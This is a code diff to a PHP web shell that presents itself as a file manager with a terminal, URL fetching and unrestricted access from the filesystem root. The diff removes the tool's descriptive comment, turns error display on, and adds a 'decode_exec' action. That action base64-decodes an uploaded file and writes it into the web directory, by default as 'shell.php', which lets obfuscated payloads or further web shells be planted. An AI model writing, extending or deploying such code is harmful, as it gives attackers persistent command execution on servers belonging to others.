@@ -1,14 +1,11 @@
 <?php
-/*
- * File Manager + Terminal + Fetch URL.
- * Unrestricted Root, Absolute Path handling.
- */
+@ini_set('display_errors', 1);
+@error_reporting(E_ALL);
 
 if (session_status() === PHP_SESSION_NONE) {
     @session_start();
 }
 
-// --- ROOT SETUP ---
 $current_file_dir = str_replace('\\', '/', dirname(__FILE__));
 define('FM_START_DIR', $current_file_dir); 
 define('FM_ROOT', '/'); 
@@ -17,8 +14,6 @@ define('FM_MAX_UPLOAD', 20 * 1024 * 1024);
 define('FM_MAX_EDIT', 2 * 1024 * 1024);
 define('FM_BACKUP_DIR', '.fm-backups');
 
-@ini_set('display_errors', '0');
-@ini_set('log_errors', '1');
 @header('X-Content-Type-Options: nosniff');
 @header('X-Frame-Options: DENY');
 @header('Referrer-Policy: no-referrer');
@@ -66,7 +61,6 @@ function full_path($rel, $mustExist = false) {
     if (strpos($rel, '/') !== 0) {
         $rel = rtrim(FM_START_DIR, '/') . '/' . $rel;
     }
-    
     $candidate = sanitize_path($rel);
     
     if ($mustExist) {
@@ -123,7 +117,6 @@ function fmt_size($n) {
     return number_format($v, $i ? 1 : 0) . ' ' . $units[$i];
 }
 
-// --- SAFE SCANDIR (Anti Blank) ---
 function fm_scandir($dir) {
     $skip = array('/proc', '/sys', '/dev', '/run');
     foreach ($skip as $s) {
@@ -178,7 +171,6 @@ function fm_exec($cmd) {
 $error = '';
 $notice = '';
 
-// --- Terminal AJAX Handler ---
 if (isset($_GET['ajax_term'])) {
     @header('Content-Type: application/json');
     if (!isset($_SESSION['csrf']) || !hash_equals($_SESSION['csrf'], (string)(isset($_POST['csrf']) ? $_POST['csrf'] : ''))) {
@@ -259,6 +251,22 @@ try {
                 atomic_write($target, $content, $targetRel);
                 audit('fetch_url', $targetRel); 
                 $notice = 'Fetched and saved: ' . $name;
+            } elseif ($action === 'decode_exec') {
+                $srcFile = full_path($rel, true);
+                if (!is_file($srcFile)) fail('Source file not found.');
+                $b64Content = @file_get_contents($srcFile);
+                if ($b64Content === false) fail('Cannot read source file.');
+                
+                $decoded = @base64_decode($b64Content);
+                if ($decoded === false) fail('Invalid Base64 content.');
+                
+                $outName = isset($_POST['decode_name']) ? safe_name($_POST['decode_name']) : 'shell.php';
+                $targetRel = rtrim($dir, '/') . '/' . $outName;
+                $target = full_path($targetRel);
+                
+                atomic_write($target, $decoded, $targetRel);
+                audit('decode_exec', $targetRel);
+                $notice = 'Decoded and saved as: ' . $outName;
             } elseif ($action === 'mkdir' || $action === 'create') {
                 $name = safe_name((string)(isset($_POST['name']) ? $_POST['name'] : ''));
                 $targetRel = rtrim($dir, '/') . '/' . $name;
